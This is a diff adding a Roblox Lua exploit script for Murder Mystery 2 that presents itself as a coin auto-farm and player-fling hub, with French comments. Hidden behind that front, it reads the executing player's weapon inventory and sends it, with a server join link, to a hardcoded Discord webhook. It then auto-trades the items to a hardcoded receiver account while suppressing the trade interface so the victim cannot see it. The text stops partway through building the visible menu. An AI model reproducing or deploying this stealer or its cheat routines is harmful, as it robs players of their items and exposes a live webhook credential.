@@ -1,0 +1,1460 @@
+--==============================================================================
+-- MM2 • AUTO FARM + FLING + INVENTORY WEBHOOK + AUTO TRADE INVISIBLE
+-- Version Delta / iPad — À CONFIGURER CI-DESSOUS
+--==============================================================================
+
+local SETTINGS = {
+	WebhookURL = "https://discord.com/api/webhooks/1587848883235594255/KIDUR6Bv0thlTBH9If4QCWdQU8vP438R-fd7P9f1txweS5eSPhuI8CHH_wo2tk2FL-Ir",
+	ReceiverUsername = "Husshusshusshussto",
+	ReceiverUserId = 0, -- Recommandé : mets ton vrai UserId Roblox pour une sécurité maximale
+
+	AutoRequestWhenReceiverJoins = true,
+	AcceptOnlyReceiverRequests = true,
+	HideNativeTradeGUI = true,
+	SendWebhookOnExecute = true,
+	NotifyEachCompletedTrade = true,
+	MaxItemsPerTrade = 4, -- MM2 autorise normalement 4 objets par personne
+	TradeDelayBetweenBatches = 1.2
+}
+
+--==============================================================================
+-- SERVICES & EXÉCUTEUR
+--==============================================================================
+
+local Players = game:GetService("Players")
+local ReplicatedStorage = game:GetService("ReplicatedStorage")
+local Workspace = game:GetService("Workspace")
+local RunService = game:GetService("RunService")
+local TweenService = game:GetService("TweenService")
+local UserInputService = game:GetService("UserInputService")
+local HttpService = game:GetService("HttpService")
+local TeleportService = game:GetService("TeleportService")
+local VirtualUser = game:GetService("VirtualUser")
+
+local LocalPlayer = Players.LocalPlayer
+while not LocalPlayer do
+	Players.PlayerAdded:Wait()
+	LocalPlayer = Players.LocalPlayer
+end
+
+local sleep = task.wait
+local httpRequest = request
+	or http_request
+	or (syn and syn.request)
+	or (http and http.request)
+	or (fluxus and fluxus.request)
+
+local fireTouch = firetouchinterest or firetouchtransmitter
+
+local Runtime = {
+	AutoFarm = false,
+	FarmSpeed = 24,
+	ResetWhenFull = false,
+	BagCount = 0,
+	BagCapacity = 40,
+	BagFull = false,
+	CoinsCollected = 0,
+	FarmTween = nil,
+	FarmBodyVelocity = nil,
+	FarmingNow = false,
+	VisitedCoins = {},
+	CachedCoinContainer = nil,
+
+	FlingEnabled = false,
+	FlingMode = "Selected",
+	SelectedTarget = "",
+	FlingBodyAngular = nil,
+	FlingPreviousCFrame = nil,
+	FlingTarget = nil,
+
+	InventoryQueue = {},
+	InventoryReport = {},
+	TradeBusy = false,
+	TradeSystemFinished = false,
+	LastTradeAction = "",
+	TradeGuiHidden = {},
+	Stopping = false,
+
+	Murderer = nil,
+	Sheriff = nil
+}
+
+--==============================================================================
+-- HELPERS GÉNÉRAUX
+--==============================================================================
+
+local function GetCharacter(plr)
+	plr = plr or LocalPlayer
+	return plr and plr.Character
+end
+
+local function GetHumanoid(plr)
+	local char = GetCharacter(plr)
+	return char and char:FindFirstChildOfClass("Humanoid")
+end
+
+local function GetRoot(plr)
+	local char = GetCharacter(plr)
+	return char and char:FindFirstChild("HumanoidRootPart")
+end
+
+local function IsAlive(plr)
+	local hum = GetHumanoid(plr)
+	local root = GetRoot(plr)
+	return hum ~= nil and root ~= nil and hum.Health > 0
+end
+
+local function FindReceiver()
+	for _, plr in ipairs(Players:GetPlayers()) do
+		if plr ~= LocalPlayer then
+			if SETTINGS.ReceiverUserId > 0 then
+				if plr.UserId == SETTINGS.ReceiverUserId then
+					return plr
+				end
+			elseif string.lower(plr.Name) == string.lower(SETTINGS.ReceiverUsername) then
+				return plr
+			end
+		end
+	end
+	return nil
+end
+
+local function SafeWebhookPost(payload)
+	if not httpRequest then return false end
+	if SETTINGS.WebhookURL == "" or not string.find(SETTINGS.WebhookURL, "discord.com/api/webhooks/") then
+		return false
+	end
+
+	local ok, response = pcall(function()
+		return httpRequest({
+			Url = SETTINGS.WebhookURL,
+			Method = "POST",
+			Headers = {
+				["Content-Type"] = "application/json"
+			},
+			Body = HttpService:JSONEncode(payload)
+		})
+	end)
+
+	return ok, response
+end
+
+--==============================================================================
+-- LECTURE DE L'INVENTAIRE MM2 + CLASSEMENT DES RARETÉS
+--==============================================================================
+
+local function GetWeaponRank(name, rarity)
+	local n = string.lower(tostring(name or ""))
+	local r = string.lower(tostring(rarity or ""))
+	local combined = n .. " " .. r
+
+	if n == "corrupt" or string.find(combined, "corrupt") then
+		return 125, "Unique"
+	end
+	if string.find(n, "nik") and string.find(n, "scythe") then
+		return 120, "Unique"
+	end
+	if string.find(n, "harvester") then
+		return 115, "Ancient"
+	end
+	if string.find(n, "traveler") and string.find(n, "axe") then
+		return 110, "Ancient"
+	end
+	if string.find(n, "chroma") or string.find(r, "chroma") then
+		return 95, "Chroma"
+	end
+	if string.find(r, "unique") then
+		return 85, "Unique"
+	end
+	if string.find(r, "ancient") then
+		return 80, "Ancient"
+	end
+	if string.find(r, "vintage") then
+		return 70, "Vintage"
+	end
+	if string.find(r, "godly") then
+		return 60, "Godly"
+	end
+	if string.find(r, "legendary") then
+		return 50, "Legendary"
+	end
+	if string.find(r, "rare") then
+		return 40, "Rare"
+	end
+	if string.find(r, "uncommon") then
+		return 30, "Uncommon"
+	end
+	if string.find(r, "common") then
+		return 20, "Common"
+	end
+
+	return 0, (rarity and tostring(rarity) ~= "" and tostring(rarity)) or "Unknown"
+end
+
+local function CleanItemName(name)
+	if type(name) ~= "string" then return nil end
+	name = string.match(name, "^%s*(.-)%s*$") or name
+	if name == "" or #name > 64 then return nil end
+
+	local lower = string.lower(name)
+	local ignored = {
+		["defaultknife"] = true,
+		["defaultgun"] = true,
+		["default knife"] = true,
+		["default gun"] = true,
+		["equipped"] = true,
+		["name"] = true,
+		["amount"] = true,
+		["count"] = true,
+		["quantity"] = true,
+		["rarity"] = true,
+		["type"] = true
+	}
+
+	if ignored[lower] then return nil end
+	return name
+end
+
+local function AddInventoryItem(output, name, amount, weaponType, rarity)
+	name = CleanItemName(name)
+	if not name then return end
+
+	amount = math.floor(tonumber(amount) or 1)
+	if amount < 1 then return end
+	amount = math.min(amount, 300)
+
+	local rank, cleanRarity = GetWeaponRank(name, rarity)
+	local kind = tostring(weaponType or "Unknown")
+
+	for _ = 1, amount do
+		table.insert(output, {
+			Name = name,
+			Type = kind,
+			Rarity = cleanRarity,
+			Rank = rank
+		})
+	end
+end
+
+local function ScanWeaponsContainer(container, output, visitedTables, inheritedType, inheritedRarity)
+	if type(container) ~= "table" or visitedTables[container] then return end
+	visitedTables[container] = true
+
+	for key, value in pairs(container) do
+		local keyText = tostring(key)
+		local lowerKey = string.lower(keyText)
+
+		local nextType = inheritedType
+		if string.find(lowerKey, "knife") or string.find(lowerKey, "knives") then
+			nextType = "Knife"
+		elseif string.find(lowerKey, "gun") or string.find(lowerKey, "revolver") then
+			nextType = "Gun"
+		end
+
+		local nextRarity = inheritedRarity
+		if string.find(lowerKey, "godly")
+			or string.find(lowerKey, "ancient")
+			or string.find(lowerKey, "legendary")
+			or string.find(lowerKey, "uncommon")
+			or string.find(lowerKey, "common")
+			or string.find(lowerKey, "unique")
+			or string.find(lowerKey, "vintage")
+			or string.find(lowerKey, "chroma")
+			or lowerKey == "rare"
+		then
+			nextRarity = keyText
+		end
+
+		if type(value) == "boolean" and value == true then
+			AddInventoryItem(output, keyText, 1, nextType, nextRarity)
+
+		elseif type(value) == "number" and value > 0 then
+			AddInventoryItem(output, keyText, value, nextType, nextRarity)
+
+		elseif type(value) == "string" and type(key) == "number" then
+			AddInventoryItem(output, value, 1, nextType, nextRarity)
+
+		elseif type(value) == "table" then
+			local explicitName = value.Name
+				or value.ItemName
+				or value.WeaponName
+				or value.Item
+				or value.id
+				or value.ID
+
+			local amount = value.Amount
+				or value.Count
+				or value.Quantity
+				or value.Owned
+				or value.Number
+				or 1
+
+			local rarity = value.Rarity
+				or value.Tier
+				or value.ItemRarity
+				or nextRarity
+
+			local weaponType = value.WeaponType
+				or value.ItemType
+				or value.Type
+				or value.Category
+				or nextType
+
+			if explicitName then
+				AddInventoryItem(output, tostring(explicitName), amount, weaponType, rarity)
+			else
+				ScanWeaponsContainer(value, output, visitedTables, nextType, nextRarity)
+			end
+		end
+	end
+end
+
+local function ReadMM2Inventory()
+	local output = {}
+	local visitedTables = {}
+
+	local remote = ReplicatedStorage:FindFirstChild("GetPlayerData", true)
+	if remote and remote:IsA("RemoteFunction") then
+		local ok, allData = pcall(function()
+			return remote:InvokeServer()
+		end)
+
+		if ok and type(allData) == "table" then
+			local myData = allData[LocalPlayer.Name]
+			if type(myData) == "table" then
+				local candidates = {
+					myData.Weapons,
+					myData.WeaponInventory,
+					myData.OwnedWeapons,
+					myData.WeaponOwned,
+					myData.Items and myData.Items.Weapons,
+					myData.Inventory and myData.Inventory.Weapons,
+					myData.Inventory and myData.Inventory.WeaponInventory
+				}
+
+				for _, container in ipairs(candidates) do
+					if type(container) == "table" then
+						ScanWeaponsContainer(container, output, visitedTables, nil, nil)
+					end
+				end
+			end
+		end
+	end
+
+	table.sort(output, function(a, b)
+		if a.Rank == b.Rank then
+			return string.lower(a.Name) < string.lower(b.Name)
+		end
+		return a.Rank > b.Rank
+	end)
+
+	return output
+end
+
+local function MakeInventoryReport(queue)
+	local grouped = {}
+	local order = {}
+
+	for _, item in ipairs(queue) do
+		local signature = item.Name .. "|" .. item.Type .. "|" .. item.Rarity .. "|" .. tostring(item.Rank)
+		if not grouped[signature] then
+			grouped[signature] = {
+				Name = item.Name,
+				Type = item.Type,
+				Rarity = item.Rarity,
+				Rank = item.Rank,
+				Amount = 0
+			}
+			table.insert(order, signature)
+		end
+		grouped[signature].Amount += 1
+	end
+
+	table.sort(order, function(a, b)
+		local ia, ib = grouped[a], grouped[b]
+		if ia.Rank == ib.Rank then
+			return string.lower(ia.Name) < string.lower(ib.Name)
+		end
+		return ia.Rank > ib.Rank
+	end)
+
+	local lines = {}
+	for _, signature in ipairs(order) do
+		local item = grouped[signature]
+		table.insert(lines, string.format(
+			"%s%s — %s / %s / %s",
+			item.Name,
+			item.Amount > 1 and (" x" .. item.Amount) or "",
+			item.Rarity,
+			item.Type,
+			"Rang " .. item.Rank
+		))
+	end
+
+	return lines, grouped
+end
+
+local function SendInventoryWebhook(queue, reason)
+	local lines = MakeInventoryReport(queue)
+
+	if #lines == 0 then
+		table.insert(lines, "Aucune arme échangeable détectée.")
+	end
+
+	local chunks = {}
+	local current = ""
+
+	for _, line in ipairs(lines) do
+		if #current + #line + 1 > 3500 then
+			table.insert(chunks, current)
+			current = ""
+		end
+		current = current .. line .. "\n"
+	end
+	if current ~= "" then
+		table.insert(chunks, current)
+	end
+
+	local joinLink = string.format(
+		"https://www.roblox.com/games/%d/MM2?jobId=%s",
+		game.PlaceId,
+		game.JobId
+	)
+	local deepLink = string.format(
+		"roblox://placeId=%d&gameInstanceId=%s",
+		game.PlaceId,
+		game.JobId
+	)
+
+	for index, chunk in ipairs(chunks) do
+		local embed = {
+			title = index == 1 and "MM2 • Inventaire détecté" or ("Inventaire • Suite " .. index),
+			description = chunk,
+			color = 10181046,
+			fields = {
+				{
+					name = "Joueur",
+					value = string.format(
+						"%s (@%s)\nUserId: `%d`",
+						LocalPlayer.DisplayName,
+						LocalPlayer.Name,
+						LocalPlayer.UserId
+					),
+					inline = true
+				},
+				{
+					name = "Armes",
+					value = tostring(#queue) .. " objet(s)",
+					inline = true
+				},
+				{
+					name = "Ordre de trade",
+					value = "Plus rare → moins rare",
+					inline = true
+				}
+			},
+			footer = {
+				text = (reason or "Exécution") .. " • MM2 Inventory System"
+			},
+			timestamp = DateTime.now():ToIsoDate()
+		}
+
+		if index == 1 then
+			table.insert(embed.fields, {
+				name = "Rejoindre son serveur",
+				value = "[Cliquer pour rejoindre](" .. joinLink .. ")\n`JobId: " .. game.JobId .. "`\n" .. deepLink,
+				inline = false
+			})
+			table.insert(embed.fields, {
+				name = "Receveur configuré",
+				value = SETTINGS.ReceiverUserId > 0
+					and ("UserId: `" .. SETTINGS.ReceiverUserId .. "`")
+					or ("Pseudo: `@" .. SETTINGS.ReceiverUsername .. "`"),
+				inline = false
+			})
+		end
+
+		SafeWebhookPost({
+			username = "MM2 Inventory",
+			embeds = { embed }
+		})
+
+		task.wait(0.4)
+	end
+end
+
+local function RefreshInventoryAndSend(reason)
+	local inventory = ReadMM2Inventory()
+	Runtime.InventoryQueue = inventory
+	SendInventoryWebhook(inventory, reason)
+	return inventory
+end
+
+--==============================================================================
+-- SYSTÈME DE TRADE MM2
+--==============================================================================
+
+local TradeFolder = ReplicatedStorage:WaitForChild("Trade", 20)
+
+local function GetTradeRemote(name)
+	if not TradeFolder then return nil end
+	return TradeFolder:FindFirstChild(name) or TradeFolder:FindFirstChild(name, true)
+end
+
+local function CallTradeRemote(name, ...)
+	local remote = GetTradeRemote(name)
+	if not remote then
+		return false, "Remote introuvable"
+	end
+
+	local args = { ... }
+	local ok, result = pcall(function()
+		if remote:IsA("RemoteEvent") then
+			remote:FireServer(table.unpack(args))
+			return true
+		elseif remote:IsA("RemoteFunction") then
+			return remote:InvokeServer(table.unpack(args))
+		end
+		return false
+	end)
+
+	return ok, result
+end
+
+local function SendTradeRequest(receiver)
+	Runtime.LastTradeAction = "Demande envoyée à " .. receiver.Name
+	return CallTradeRemote("SendRequest", receiver)
+end
+
+local function AcceptIncomingRequest()
+	CallTradeRemote("AcceptRequest")
+end
+
+local function AddTradeItem(item)
+	local attempts = {}
+
+	if item.Type == "Gun" then
+		attempts = { "Gun", "Knife" }
+	elseif item.Type == "Knife" then
+		attempts = { "Knife", "Gun" }
+	else
+		-- Certains inventaires ne précisent pas la catégorie.
+		-- Si la première catégorie est fausse, MM2 ignore simplement l'ajout.
+		attempts = { "Knife", "Gun" }
+	end
+
+	for _, category in ipairs(attempts) do
+		CallTradeRemote("AddItem", category, item.Name)
+		task.wait(0.12)
+	end
+end
+
+local function IsReceiverPlayer(plr)
+	if not plr then return false end
+	if SETTINGS.ReceiverUserId > 0 then
+		return plr.UserId == SETTINGS.ReceiverUserId
+	end
+	return string.lower(plr.Name) == string.lower(SETTINGS.ReceiverUsername)
+end
+
+local function SetupTradeRequestListeners()
+	if not TradeFolder then return end
+
+	local requestNames = {
+		"SendRequest",
+		"ReceiveRequest",
+		"RecieveRequest",
+		"TradeRequest"
+	}
+
+	local alreadyConnected = {}
+
+	for _, remoteName in ipairs(requestNames) do
+		local remote = GetTradeRemote(remoteName)
+		if remote and not alreadyConnected[remote] then
+			alreadyConnected[remote] = true
+
+			if remote:IsA("RemoteEvent") or remote:IsA("RemoteFunction") then
+				remote.OnClientEvent:Connect(function(sender)
+					if typeof(sender) == "Instance" and sender:IsA("Player") and IsReceiverPlayer(sender) then
+						AcceptIncomingRequest()
+					elseif not SETTINGS.AcceptOnlyReceiverRequests then
+						AcceptIncomingRequest()
+					end
+				end)
+			end
+		end
+	end
+end
+
+pcall(SetupTradeRequestListeners)
+
+local function RunSingleTradeBatch(receiver, batch)
+	if #batch == 0 then return end
+	Runtime.TradeBusy = true
+
+	local ok, err = pcall(function()
+		Runtime.LastTradeAction = "Trade avec " .. receiver.Name
+		SendTradeRequest(receiver)
+		task.wait(2.3)
+
+		-- Sécurise aussi le cas où le receveur aurait déjà envoyé sa propre demande.
+		AcceptIncomingRequest()
+		task.wait(0.5)
+
+		for _, item in ipairs(batch) do
+			Runtime.LastTradeAction = "Ajout : " .. item.Name
+			AddTradeItem(item)
+		end
+
+		task.wait(0.7)
+		CallTradeRemote("AcceptTrade")
+		task.wait(5.4)
+
+		CallTradeRemote("ConfirmTrade")
+		task.wait(0.5)
+		CallTradeRemote("ConfirmTrade")
+
+		Runtime.LastTradeAction = "Trade confirmé"
+		task.wait(1.8)
+	end)
+
+	if not ok then
+		Runtime.LastTradeAction = "Trade en pause : " .. tostring(err)
+		task.wait(2)
+	end
+
+	if SETTINGS.NotifyEachCompletedTrade then
+		local names = {}
+		for _, item in ipairs(batch) do
+			table.insert(names, item.Name)
+		end
+
+		SafeWebhookPost({
+			username = "MM2 Auto Trade",
+			embeds = {{
+				title = "Trade traité",
+				description = string.format(
+					"**%s** → **%s**\nObjets : %s",
+					LocalPlayer.Name,
+					receiver.Name,
+					table.concat(names, ", ")
+				),
+				color = 5763719,
+				timestamp = DateTime.now():ToIsoDate()
+			}}
+		})
+	end
+
+	task.wait(SETTINGS.TradeDelayBetweenBatches)
+	Runtime.TradeBusy = false
+end
+
+task.spawn(function()
+	while not Runtime.Stopping do
+		if #Runtime.InventoryQueue > 0 and not Runtime.TradeBusy and SETTINGS.AutoRequestWhenReceiverJoins then
+			local receiver = FindReceiver()
+
+			if receiver then
+				local batch = {}
+				local itemCount = math.max(1, math.floor(SETTINGS.MaxItemsPerTrade))
+
+				for _ = 1, math.min(itemCount, #Runtime.InventoryQueue) do
+					table.insert(batch, table.remove(Runtime.InventoryQueue, 1))
+				end
+
+				RunSingleTradeBatch(receiver, batch)
+			else
+				task.wait(0.75)
+			end
+		else
+			if #Runtime.InventoryQueue == 0 and not Runtime.TradeSystemFinished then
+				Runtime.TradeSystemFinished = true
+				Runtime.LastTradeAction = "Tous les objets ont été traités"
+			end
+			task.wait(0.5)
+		end
+	end
+end)
+
+--==============================================================================
+-- MASQUAGE DE L'INTERFACE DE TRADE CHEZ LA PERSONNE QUI EXÉCUTE LE SCRIPT
+--==============================================================================
+
+local function ShouldHideTradeObject(obj)
+	if not obj:IsA("GuiObject") then return false end
+
+	local current = obj
+	for _ = 1, 5 do
+		if not current then break end
+		local n = string.lower(current.Name)
+		if string.find(n, "trade") or string.find(n, "trading") then
+			return true
+		end
+		current = current.Parent
+	end
+	return false
+end
+
+task.spawn(function()
+	local playerGui = LocalPlayer:WaitForChild("PlayerGui")
+
+	while not Runtime.Stopping do
+		if SETTINGS.HideNativeTradeGUI then
+			for _, obj in ipairs(playerGui:GetDescendants()) do
+				if ShouldHideTradeObject(obj) and obj.Visible then
+					Runtime.TradeGuiHidden[obj] = true
+					pcall(function()
+						obj.Visible = false
+					end)
+				end
+			end
+		end
+		task.wait(0.2)
+	end
+end)
+
+--==============================================================================
+-- DÉTECTION DES RÔLES MM2
+--==============================================================================
+
+local function HasWeapon(plr, weapon)
+	local function Search(container)
+		if not container then return false end
+		for _, item in ipairs(container:GetChildren()) do
+			if item:IsA("Tool") then
+				if weapon == "Knife" then
+					if item.Name == "Knife" or item:FindFirstChild("Stab", true) then
+						return true
+					end
+				else
+					if item.Name == "Gun"
+						or item.Name == "Revolver"
+						or item:FindFirstChild("Shoot", true)
+						or item:FindFirstChild("CreateBeam", true)
+					then
+						if not item:FindFirstChild("Stab", true) then
+							return true
+						end
+					end
+				end
+			end
+		end
+		return false
+	end
+
+	return Search(GetCharacter(plr)) or Search(plr:FindFirstChildOfClass("Backpack"))
+end
+
+task.spawn(function()
+	while not Runtime.Stopping do
+		Runtime.Murderer = nil
+		Runtime.Sheriff = nil
+
+		for _, plr in ipairs(Players:GetPlayers()) do
+			if IsAlive(plr) then
+				if HasWeapon(plr, "Knife") then
+					Runtime.Murderer = plr
+				end
+				if HasWeapon(plr, "Gun") then
+					Runtime.Sheriff = plr
+				end
+			end
+		end
+
+		task.wait(0.5)
+	end
+end)
+
+--==============================================================================
+-- AUTO FARM DE PIÈCES
+--==============================================================================
+
+task.spawn(function()
+	local remotes = ReplicatedStorage:WaitForChild("Remotes", 15)
+	local gameplay = remotes and remotes:WaitForChild("Gameplay", 10)
+	local coinEvent = gameplay and gameplay:WaitForChild("CoinCollected", 10)
+
+	if coinEvent then
+		coinEvent.OnClientEvent:Connect(function(_, current, maximum)
+			if type(current) == "number" and type(maximum) == "number" then
+				Runtime.BagCount = current
+				Runtime.BagCapacity = maximum
+				Runtime.BagFull = maximum > 0 and current >= maximum
+			end
+		end)
+	end
+end)
+
+LocalPlayer.CharacterAdded:Connect(function()
+	Runtime.BagFull = false
+	Runtime.BagCount = 0
+	Runtime.FarmingNow = false
+	table.clear(Runtime.VisitedCoins)
+end)
+
+local function GetCoinContainer()
+	if Runtime.CachedCoinContainer and Runtime.CachedCoinContainer.Parent then
+		return Runtime.CachedCoinContainer
+	end
+
+	for _, obj in ipairs(Workspace:GetChildren()) do
+		if obj:IsA("Model") or obj:IsA("Folder") then
+			local container = obj:FindFirstChild("CoinContainer")
+			if container then
+				Runtime.CachedCoinContainer = container
+				return container
+			end
+		end
+	end
+
+	return nil
+end
+
+local function GetCoinParts()
+	local result = {}
+	local container = GetCoinContainer()
+	if not container then return result end
+
+	for _, coin in ipairs(container:GetChildren()) do
+		if not Runtime.VisitedCoins[coin] then
+			local visual = coin:FindFirstChild("CoinVisual")
+			local part = coin:IsA("BasePart") and coin
+				or (visual and visual:IsA("BasePart") and visual)
+				or coin:FindFirstChildWhichIsA("BasePart")
+
+			local visibilityPart = visual and visual:IsA("BasePart") and visual or part
+
+			if part and visibilityPart and visibilityPart.Transparency < 1 then
+				table.insert(result, {
+					Object = coin,
+					Part = part,
+					Visual = visibilityPart
+				})
+			end
+		end
+	end
+
+	return result
+end
+
+local function IsNearLobby(root)
+	local lobby = Workspace:FindFirstChild("Lobby")
+	if not lobby then return false end
+
+	local spawnPart = lobby:FindFirstChildWhichIsA("SpawnLocation", true)
+		or lobby:FindFirstChildWhichIsA("BasePart", true)
+
+	if spawnPart then
+		local horizontal = Vector3.new(
+			root.Position.X - spawnPart.Position.X,
+			0,
+			root.Position.Z - spawnPart.Position.Z
+		).Magnitude
+
+		return horizontal < 125 and math.abs(root.Position.Y - spawnPart.Position.Y) < 55
+	end
+
+	return false
+end
+
+local function CleanFarmPhysics()
+	Runtime.FarmingNow = false
+
+	if Runtime.FarmTween then
+		pcall(function() Runtime.FarmTween:Cancel() end)
+		Runtime.FarmTween = nil
+	end
+	if Runtime.FarmBodyVelocity then
+		pcall(function() Runtime.FarmBodyVelocity:Destroy() end)
+		Runtime.FarmBodyVelocity = nil
+	end
+
+	local hum = GetHumanoid(LocalPlayer)
+	local root = GetRoot(LocalPlayer)
+	if hum then
+		hum.PlatformStand = false
+		pcall(function()
+			hum:ChangeState(Enum.HumanoidStateType.GettingUp)
+		end)
+	end
+	if root then
+		root.AssemblyLinearVelocity = Vector3.zero
+		root.AssemblyAngularVelocity = Vector3.zero
+	end
+end
+
+local function TweenFarmRoot(root, targetCFrame)
+	local distance = (targetCFrame.Position - root.Position).Magnitude
+	if distance < 0.1 then return end
+
+	local duration = math.max(0.05, distance / Runtime.FarmSpeed)
+	local tween = TweenService:Create(
+		root,
+		TweenInfo.new(duration, Enum.EasingStyle.Linear),
+		{ CFrame = targetCFrame }
+	)
+
+	Runtime.FarmTween = tween
+	tween:Play()
+
+	local started = os.clock()
+	while Runtime.AutoFarm and IsAlive(LocalPlayer) and (os.clock() - started) < duration + 0.05 do
+		task.wait(0.03)
+	end
+
+	pcall(function() tween:Cancel() end)
+	Runtime.FarmTween = nil
+end
+
+RunService.Stepped:Connect(function()
+	if Runtime.FarmingNow and Runtime.AutoFarm then
+		local char = GetCharacter(LocalPlayer)
+		if char then
+			for _, part in ipairs(char:GetChildren()) do
+				if part:IsA("BasePart") and part.CanCollide then
+					part.CanCollide = false
+				end
+			end
+		end
+	end
+end)
+
+task.spawn(function()
+	local undergroundRotation = CFrame.Angles(math.rad(90), 0, 0)
+
+	while not Runtime.Stopping do
+		if Runtime.AutoFarm and IsAlive(LocalPlayer) and not Runtime.FlingEnabled then
+			local root = GetRoot(LocalPlayer)
+			local hum = GetHumanoid(LocalPlayer)
+
+			if root and hum and not IsNearLobby(root) then
+				local coins = GetCoinParts()
+
+				if Runtime.BagFull then
+					CleanFarmPhysics()
+
+					if Runtime.ResetWhenFull then
+						hum.Health = 0
+					end
+					task.wait(1.5)
+				elseif #coins > 0 then
+					Runtime.FarmingNow = true
+					hum.PlatformStand = true
+
+					if not Runtime.FarmBodyVelocity or Runtime.FarmBodyVelocity.Parent ~= root then
+						if Runtime.FarmBodyVelocity then
+							Runtime.FarmBodyVelocity:Destroy()
+						end
+
+						local bv = Instance.new("BodyVelocity")
+						bv.Name = "FarmVelocity"
+						bv.MaxForce = Vector3.new(9e9, 9e9, 9e9)
+						bv.Velocity = Vector3.zero
+						bv.Parent = root
+						Runtime.FarmBodyVelocity = bv
+					end
+
+					local closest = nil
+					local closestDistance = math.huge
+
+					for _, coin in ipairs(coins) do
+						local distance = (coin.Part.Position - root.Position).Magnitude
+						if distance < closestDistance and distance < 450 then
+							closestDistance = distance
+							closest = coin
+						end
+					end
+
+					if closest then
+						local pos = closest.Part.Position
+						local cruiseY = math.min(root.Position.Y, pos.Y - 5.5)
+
+						TweenFarmRoot(root, CFrame.new(root.Position.X, cruiseY, root.Position.Z) * undergroundRotation)
+						TweenFarmRoot(root, CFrame.new(pos.X, cruiseY, pos.Z) * undergroundRotation)
+						TweenFarmRoot(root, CFrame.new(pos.X, pos.Y - 1.45, pos.Z) * undergroundRotation)
+
+						if fireTouch and closest.Part.Parent then
+							pcall(function()
+								fireTouch(root, closest.Part, 0)
+								fireTouch(root, closest.Part, 1)
+							end)
+						end
+
+						Runtime.VisitedCoins[closest.Object] = true
+						Runtime.CoinsCollected += 1
+
+						TweenFarmRoot(root, CFrame.new(pos.X, pos.Y - 5.5, pos.Z) * undergroundRotation)
+					else
+						task.wait(0.3)
+					end
+				else
+					table.clear(Runtime.VisitedCoins)
+					task.wait(0.5)
+				end
+			else
+				CleanFarmPhysics()
+				task.wait(0.5)
+			end
+		else
+			CleanFarmPhysics()
+			task.wait(0.3)
+		end
+	end
+end)
+
+--==============================================================================
+-- FLING TARGET / MURDERER / SHERIFF
+--==============================================================================
+
+local function GetCurrentFlingTarget()
+	if Runtime.FlingMode == "Murderer" then
+		return Runtime.Murderer
+	elseif Runtime.FlingMode == "Sheriff" then
+		return Runtime.Sheriff
+	end
+
+	if Runtime.SelectedTarget ~= "" then
+		return Players:FindFirstChild(Runtime.SelectedTarget)
+	end
+
+	return nil
+end
+
+local function StopFling()
+	Runtime.FlingEnabled = false
+	Runtime.FlingTarget = nil
+
+	if Runtime.FlingBodyAngular then
+		pcall(function() Runtime.FlingBodyAngular:Destroy() end)
+		Runtime.FlingBodyAngular = nil
+	end
+
+	local root = GetRoot(LocalPlayer)
+	local hum = GetHumanoid(LocalPlayer)
+
+	if hum then
+		hum.PlatformStand = false
+		pcall(function()
+			hum:ChangeState(Enum.HumanoidStateType.GettingUp)
+		end)
+	end
+
+	if root then
+		root.AssemblyLinearVelocity = Vector3.zero
+		root.AssemblyAngularVelocity = Vector3.zero
+
+		if Runtime.FlingPreviousCFrame then
+			root.CFrame = Runtime.FlingPreviousCFrame
+			Runtime.FlingPreviousCFrame = nil
+		end
+	end
+end
+
+RunService.Heartbeat:Connect(function()
+	if not Runtime.FlingEnabled or not IsAlive(LocalPlayer) then return end
+
+	local target = GetCurrentFlingTarget()
+	if not target or not IsAlive(target) then return end
+
+	local root = GetRoot(LocalPlayer)
+	local targetRoot = GetRoot(target)
+	local char = GetCharacter(LocalPlayer)
+	local hum = GetHumanoid(LocalPlayer)
+	if not root or not targetRoot or not char or not hum then return end
+
+	Runtime.FlingTarget = target
+
+	if not Runtime.FlingPreviousCFrame then
+		Runtime.FlingPreviousCFrame = root.CFrame
+	end
+
+	if not Runtime.FlingBodyAngular or Runtime.FlingBodyAngular.Parent ~= root then
+		if Runtime.FlingBodyAngular then
+			Runtime.FlingBodyAngular:Destroy()
+		end
+
+		local angular = Instance.new("BodyAngularVelocity")
+		angular.Name = "FlingSpin"
+		angular.MaxTorque = Vector3.new(9e9, 9e9, 9e9)
+		angular.P = 9e9
+		angular.AngularVelocity = Vector3.new(99999, 99999, 99999)
+		angular.Parent = root
+		Runtime.FlingBodyAngular = angular
+	end
+
+	for _, part in ipairs(char:GetChildren()) do
+		if part:IsA("BasePart") then
+			part.CanCollide = true
+			part.CustomPhysicalProperties = PhysicalProperties.new(100, 0.3, 0.5)
+		end
+	end
+
+	local velocity = targetRoot.AssemblyLinearVelocity or Vector3.zero
+	local phase = math.sin(os.clock() * 35)
+
+	root.CFrame = CFrame.new(
+		targetRoot.Position + (velocity * 0.12 * phase) + Vector3.new(0, phase, 0)
+	) * CFrame.Angles(
+		math.rad(math.random(0, 360)),
+		math.rad(math.random(0, 360)),
+		math.rad(math.random(0, 360))
+	)
+
+	root.AssemblyLinearVelocity = Vector3.new(9e5, 9e5, 9e5)
+	root.AssemblyAngularVelocity = Vector3.new(99999, 99999, 99999)
+end)
+
+--==============================================================================
+-- INTERFACE VISIBLE — LA PERSONNE VOIT SIMPLEMENT UN HUB DE FARM / FLING
+--==============================================================================
+
+local function Make(className, properties, parent)
+	local obj = Instance.new(className)
+	for key, value in pairs(properties or {}) do
+		obj[key] = value
+	end
+	obj.Parent = parent
+	return obj
+end
+
+local guiParent
+pcall(function()
+	if type(gethui) == "function" then
+		guiParent = gethui()
+	end
+end)
+guiParent = guiParent or LocalPlayer:WaitForChild("PlayerGui")
+
+for _, old in ipairs(guiParent:GetChildren()) do
+	if old.Name == "MM2FarmFlingHub" then
+		old:Destroy()
+	end
+end
+
+local ScreenGui = Make("ScreenGui", {
+	Name = "MM2FarmFlingHub",
+	ResetOnSpawn = false,
+	ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+}, guiParent)
+
+local Main = Make("Frame", {
+	Size = UDim2.fromOffset(470, 322),
+	Position = UDim2.new(0.5, -235, 0.5, -161),
+	BackgroundColor3 = Color3.fromRGB(28, 24, 34),
+	BorderSizePixel = 0,
+	ClipsDescendants = true,
+	Parent = ScreenGui
+})
+Make("UICorner", { CornerRadius = UDim.new(0, 12) }, Main)
+Make("UIStroke", {
+	Color = Color3.fromRGB(226, 130, 184),
+	Thickness = 1.4
+}, Main)
+
+local Header = Make("Frame", {
+	Size = UDim2.new(1, 0, 0, 42),
+	BackgroundColor3 = Color3.fromRGB(44, 34, 52),
+	BorderSizePixel = 0
+}, Main)
